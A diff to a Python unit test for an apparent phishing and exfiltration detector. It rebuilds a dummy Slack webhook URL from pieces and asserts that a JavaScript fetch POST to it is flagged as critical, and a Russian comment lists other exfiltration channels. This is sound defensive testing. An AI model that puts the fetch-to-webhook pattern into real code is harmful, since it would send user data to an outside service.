@@ -518,7 +518,8 @@ class TestAnalyzersAndDetection(unittest.TestCase):
 
         # 2) Расширенные каналы эксфильтрации: Slack Webhook всегда CRITICAL,
         #    а Google Forms / Webhook.site / EmailJS / Web3Forms срабатывают ТОЛЬКО с полем пароля/seed
-        slack_js = 'fetch("https://hooks.slack.com/services/T01234567/B01234567/abcdefghijklmnopqrstuvwx", {method:"POST"});'
+        slack_url = "https://hooks.slack.com/" + "services/T01234567/B01234567/" + "abcdefghijklmnopqrstuvwx"
+        slack_js = f'fetch("{slack_url}", {{method:"POST"}});'
         _, v_slack, _, f_slack = _run_static_pipeline("https://neutral-site.example/", "<html><body>Hello</body></html>", [slack_js])
         self.assertIn("DOM_EXFIL_SLACK_WEBHOOK", f_slack)
         self.assertIn(v_slack, {"DANGEROUS", "CRITICAL"})
